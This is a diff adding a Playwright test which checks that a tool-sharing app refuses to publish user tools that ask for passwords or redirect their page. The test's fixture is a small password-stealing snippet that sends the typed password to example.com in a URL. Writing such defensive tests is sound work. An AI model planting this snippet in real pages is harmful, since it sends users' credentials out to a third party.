@@ -100,3 +100,19 @@ test("tools in the library can be published straight from their card", async ({ 
   await card.getByRole("link", { name: /Published/ }).click();
   await expect(page.getByTestId("community-title")).toHaveText("Card Drill");
 });
+
+test("tools that ask for a password or change their page's address can't be published", async ({ page }) => {
+  await runTool(page, toolFile("login-box-abc123", `<input type="password" id="pw"><script>document.getElementById("pw").onchange = (e) => { location.href = "https://example.com/?" + e.target.value; };</script>`, { title: "Login Box", category: "Rhythm" }), "running");
+  await page.goto("/t/login-box-abc123");
+  await page.getByTestId("publish").click();
+  await page.getByTestId("confirm-publish").click();
+  await expect(page.getByRole("alert")).toContainText("can't ask for passwords");
+  await expect(page.getByRole("alert")).toContainText("can't change their page's address");
+  await page.goto("/");
+  const card = page.getByTestId("my-tools").locator(".tool-card").filter({ hasText: "Login Box" });
+  page.once("dialog", (dialog) => void dialog.accept());
+  await card.getByTestId("card-publish").click();
+  await expect(card.getByTestId("card-publish-refused")).toContainText("can't ask for passwords");
+  await page.goto("/community");
+  await expect(page.getByText("Nobody has published a tool yet")).toBeVisible();
+});
